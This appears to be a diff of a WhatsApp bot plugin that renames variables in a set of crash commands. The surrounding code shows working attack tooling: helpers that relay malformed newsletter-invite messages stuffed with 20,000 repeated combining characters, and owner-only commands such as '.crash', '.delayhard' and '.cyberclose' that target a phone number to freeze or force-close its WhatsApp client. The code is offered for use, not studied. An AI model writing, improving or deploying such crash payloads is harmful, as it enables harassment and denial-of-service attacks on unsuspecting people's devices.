@@ -4,7 +4,7 @@ const config = require("../config.js");
 const callback = (delay) => new Promise((resolve) => setTimeout(resolve, delay));
 async function sendHelper(sock, arg) {
   try {
-    const options = {
+    const newsletterInfo = {
       botInvokeMessage: {
         message: {
           newsletterAdminInviteMessage: {
@@ -17,14 +17,14 @@ async function sendHelper(sock, arg) {
         },
       },
     };
-    await sock.relayMessage(arg, options, {
+    await sock.relayMessage(arg, newsletterInfo, {
       userJid: arg,
     });
   } catch (err) {}
 }
 async function sendHelper2(sock, arg) {
   try {
-    const options = {
+    const newsletterInfo = {
       botInvokeMessage: {
         message: {
           newsletterAdminInviteMessage: {
@@ -37,7 +37,7 @@ async function sendHelper2(sock, arg) {
         },
       },
     };
-    await sock.relayMessage(arg, options, {
+    await sock.relayMessage(arg, newsletterInfo, {
       userJid: arg,
     });
   } catch (err) {}
@@ -46,7 +46,7 @@ async function sendHelper3(sock, arg) {
   try {
     const repeatResult = "ោ៝".repeat(20000);
     const repeatResult2 = "ꦾ".repeat(20000);
-    const options = {
+    const newsletterInfo = {
       newsletterAdminInviteMessage: {
         newsletterJid: "1234567891234@newsletter",
         newsletterName: "Blank Attack" + "ោ៝".repeat(20000),
@@ -59,7 +59,7 @@ async function sendHelper3(sock, arg) {
         },
       },
     };
-    await sock.relayMessage(arg, options, {
+    await sock.relayMessage(arg, newsletterInfo, {
       participant: {
         jid: arg,
       },
@@ -168,7 +168,7 @@ async function fn(arg, arg2) {
 }
 async function sendHelper6(sock, arg) {
   try {
-    const options = {
+    const newsletterInfo = {
       botInvokeMessage: {
         message: {
           newsletterAdminInviteMessage: {
@@ -195,7 +195,7 @@ async function sendHelper6(sock, arg) {
         ],
       },
     };
-    await sock.relayMessage(arg, options, {
+    await sock.relayMessage(arg, newsletterInfo, {
       userJid: arg,
     });
   } catch (err) {}
@@ -364,12 +364,12 @@ module.exports = [
     description: "Full crash attack on a target number",
     usage: ".cyberdestroy <number>",
     ownerOnly: true,
-    async handler(sock, msg, arg, extra) {
+    async handler(sock, msg, args, extra) {
       const chatId = extra.chatId || msg.key.remoteJid;
       const sendOptions = {
         quoted: msg,
       };
-      if (!arg[0]) {
+      if (!args[0]) {
         return sock.sendMessage(
           chatId,
           {
@@ -378,10 +378,10 @@ module.exports = [
           sendOptions,
         );
       }
-      const replaced = arg[0].replace(/[^0-9]/g, "");
-      const text = replaced + "@s.whatsapp.net";
+      const cleanNumber = args[0].replace(/[^0-9]/g, "");
+      const text = cleanNumber + "@s.whatsapp.net";
       const content = {
-        text: "💀 *Target:* " + replaced + "\n⚡ *Full attack initiated...*",
+        text: "💀 *Target:* " + cleanNumber + "\n⚡ *Full attack initiated...*",
       };
       const sendOptions2 = {
         quoted: msg,
@@ -396,7 +396,7 @@ module.exports = [
         await callback(800);
       }
       const content2 = {
-        text: "✅ *Attack completed on " + replaced + "*",
+        text: "✅ *Attack completed on " + cleanNumber + "*",
       };
       const sendOptions3 = {
         quoted: msg,
@@ -419,12 +419,12 @@ module.exports = [
     description: "Crash/freeze a target number",
     usage: ".crash <number>",
     ownerOnly: true,
-    async handler(sock, msg, arg, extra) {
+    async handler(sock, msg, args, extra) {
       const chatId = extra.chatId || msg.key.remoteJid;
       const sendOptions = {
         quoted: msg,
       };
-      if (!arg[0]) {
+      if (!args[0]) {
         return sock.sendMessage(
           chatId,
           {
@@ -433,10 +433,10 @@ module.exports = [
           sendOptions,
         );
       }
-      const replaced = arg[0].replace(/[^0-9]/g, "");
-      const text = replaced + "@s.whatsapp.net";
+      const cleanNumber = args[0].replace(/[^0-9]/g, "");
+      const text = cleanNumber + "@s.whatsapp.net";
       const content = {
-        text: "💀 *Target:* " + replaced + "\n⚡ *Crash initiated...*",
+        text: "💀 *Target:* " + cleanNumber + "\n⚡ *Crash initiated...*",
       };
       const sendOptions2 = {
         quoted: msg,
@@ -465,12 +465,12 @@ module.exports = [
     description: "Hard crash attack (multiple rounds) on target",
     usage: ".delayhard <number>",
     ownerOnly: true,
-    async handler(sock, msg, arg, extra) {
+    async handler(sock, msg, args, extra) {
       const chatId = extra.chatId || msg.key.remoteJid;
       const sendOptions = {
         quoted: msg,
       };
-      if (!arg[0]) {
+      if (!args[0]) {
         return sock.sendMessage(
           chatId,
           {
@@ -479,10 +479,10 @@ module.exports = [
           sendOptions,
         );
       }
-      const replaced = arg[0].replace(/[^0-9]/g, "");
-      const text = replaced + "@s.whatsapp.net";
+      const cleanNumber = args[0].replace(/[^0-9]/g, "");
+      const text = cleanNumber + "@s.whatsapp.net";
       const content = {
-        text: "💀 *Target:* " + replaced + "\n⚡ *Hard attack initiated...*",
+        text: "💀 *Target:* " + cleanNumber + "\n⚡ *Hard attack initiated...*",
       };
       const sendOptions2 = {
         quoted: msg,
@@ -513,12 +513,12 @@ module.exports = [
     description: "Force-close WhatsApp on target number",
     usage: ".cyberclose <number>",
     ownerOnly: true,
-    async handler(sock, msg, arg, extra) {
+    async handler(sock, msg, args, extra) {
       const chatId = extra.chatId || msg.key.remoteJid;
       const sendOptions = {
         quoted: msg,
       };
-      if (!arg[0]) {
+      if (!args[0]) {
         return sock.sendMessage(
           chatId,
           {
@@ -527,10 +527,10 @@ module.exports = [
           sendOptions,
         );
       }
-      const replaced = arg[0].replace(/[^0-9]/g, "");
-      const text = replaced + "@s.whatsapp.net";
+      const cleanNumber = args[0].replace(/[^0-9]/g, "");
+      const text = cleanNumber + "@s.whatsapp.net";
       const content = {
-        text: "💀 *Target:* " + replaced + "\n⚡ *Force-close attack initiated...*",
+        text: "💀 *Target:* " + cleanNumber + "\n⚡ *Force-close attack initiated...*",
       };
       const sendOptions2 = {
         quoted: msg,
